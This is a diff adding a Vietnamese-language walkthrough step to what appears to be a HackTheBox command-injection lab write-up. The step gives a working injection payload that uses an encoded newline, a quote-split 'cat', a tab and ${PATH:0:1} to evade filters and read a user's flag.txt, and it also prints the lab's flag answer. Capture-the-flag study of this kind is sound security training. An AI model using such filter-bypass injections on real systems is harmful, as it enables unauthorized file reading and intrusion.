@@ -100,8 +100,20 @@ Như vậy ta thấy file `index.php` nặng 1613 bytes
 
 > **Đáp án:** `1nj3c70r`
 
+---
 
+### Q7: Use what you learned in this section find the content of flag.txt in the home folder of the user you previously found.
 
+Để lấy được flag, mình sẽ thay lệnh `IP` gốc thành `ip=127.0.0.1%0ac’a’t%09${PATH:0:1}home${PATH:0:1}1nj3c70r${PATH:0:1}flag.txt`  
+`%0a` đây là phím xuống dòng  
+`c’a’t` khi ghép vào thì đây là từ `cat` trong linux thì từ này là xem nội dung của 1 file  
+`%09` đây là phím Tab dùng trong biến môi trường `IFS`  
+`${PATH:0:1}` chứa danh sách các thư mục hệ thống và luôn bắt đầu bằng thư mục gốc `/`  
+`home...1nj3c70r...flag.txt` tên thư mục và tệp tin cần lấy
+
+![frontend](./images/pic11.jpg)
+
+> **Đáp án:** `HTB{b451c_f1l73r5_w0n7_570p_m3}`
 
 
 
